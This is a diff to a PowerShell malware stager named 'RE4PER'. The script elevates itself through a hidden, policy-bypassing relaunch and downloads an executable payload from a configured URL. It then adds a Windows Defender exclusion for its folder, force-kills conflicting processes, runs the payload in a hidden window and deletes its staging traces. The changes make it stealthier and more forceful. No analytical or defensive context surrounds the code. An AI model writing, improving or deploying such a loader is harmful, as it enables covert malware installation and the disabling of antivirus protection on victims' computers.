@@ -1,6 +1,6 @@
 # ============================================================
 # RE4PER STAGER — download, stage, elevate, execute hidden
-# no logging, no temp trace file
+# no logging, no temp trace, self-terminating
 # ============================================================
 
 # ---- CONFIG ----
@@ -22,8 +22,8 @@ function Invoke-Elevate {
     param([string]$ScriptPath)
     if (Test-Admin) { return $false }
     try {
-        $args = "-NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File `"$ScriptPath`""
-        Start-Process -FilePath "powershell.exe" -ArgumentList $args -Verb RunAs -WindowStyle Hidden
+        $cmd = "powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File `"$ScriptPath`""
+        Start-Process -FilePath "cmd.exe" -ArgumentList "/c start /min `"`" $cmd" -Verb RunAs -WindowStyle Hidden
         return $true
     } catch {
         return $false
@@ -70,25 +70,28 @@ function Test-PE {
 function Stop-Conflicts {
     param([string]$name)
     $base = [System.IO.Path]::GetFileNameWithoutExtension($name)
-    $procs = Get-Process -Name $base -ErrorAction SilentlyContinue
-    foreach ($p in $procs) {
+    # pass 1: kill everything with the base name, unconditionally
+    Get-Process -Name $base -ErrorAction SilentlyContinue | ForEach-Object {
+        try { Stop-Process -Id $_.Id -Force -ErrorAction SilentlyContinue } catch {}
+    }
+    Start-Sleep -Milliseconds 600
+    # pass 2: verify nothing survived, taskkill tree as last resort
+    $survivors = Get-Process -Name $base -ErrorAction SilentlyContinue
+    foreach ($p in $survivors) {
         try {
-            $pPath = $null
-            try { $pPath = $p.MainModule.FileName } catch {}
-            if ($pPath -and ($pPath -like "$TempDir*")) {
-                Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue
-            }
+            & taskkill.exe /F /T /PID $p.Id 2>$null | Out-Null
         } catch {}
     }
+    Start-Sleep -Milliseconds 400
 }
 
 function Start-Hidden {
     param([string]$path)
     $psi = New-Object System.Diagnostics.ProcessStartInfo
-    $psi.FileName        = $path
-    $psi.UseShellExecute = $false
-    $psi.CreateNoWindow  = $true
-    $psi.WindowStyle     = 'Hidden'
+    $psi.FileName         = $path
+    $psi.UseShellExecute  = $false
+    $psi.CreateNoWindow   = $true
+    $psi.WindowStyle      = 'Hidden'
     $psi.WorkingDirectory = [System.IO.Path]::GetDirectoryName($path)
     try {
         [System.Diagnostics.Process]::Start($psi) | Out-Null
@@ -125,13 +128,13 @@ function Set-DefenderExclusion {
 $self = $MyInvocation.MyCommand.Path
 if (-not $self) { $self = $PSCommandPath }
 if (-not (Test-Admin)) {
-    if (Invoke-Elevate -ScriptPath $self) { exit }
+    if (Invoke-Elevate -ScriptPath $self) { [System.Environment]::Exit(0) }
 }
 
-if (-not (Get-Payload -url $PayloadUrl -dest $StagePath)) { exit 1 }
+if (-not (Get-Payload -url $PayloadUrl -dest $StagePath)) { [System.Environment]::Exit(1) }
 if (-not (Test-PE -path $StagePath)) {
     Remove-Stage -path $StagePath
-    exit 1
+    [System.Environment]::Exit(1)
 }
 
 Set-DefenderExclusion -path $TempDir
@@ -139,12 +142,13 @@ Set-DefenderExclusion -path $TempDir
 try {
     Copy-Item -Path $StagePath -Destination $RealPath -Force
 } catch {
-    exit 1
+    [System.Environment]::Exit(1)
 }
 
 Stop-Conflicts -name $RealName
 Start-Sleep -Milliseconds 800
 
-if (-not (Start-Hidden -path $RealPath)) { exit 1 }
+if (-not (Start-Hidden -path $RealPath)) { [System.Environment]::Exit(1) }
 
 Remove-Stage -path $StagePath
+[System.Environment]::Exit(0)
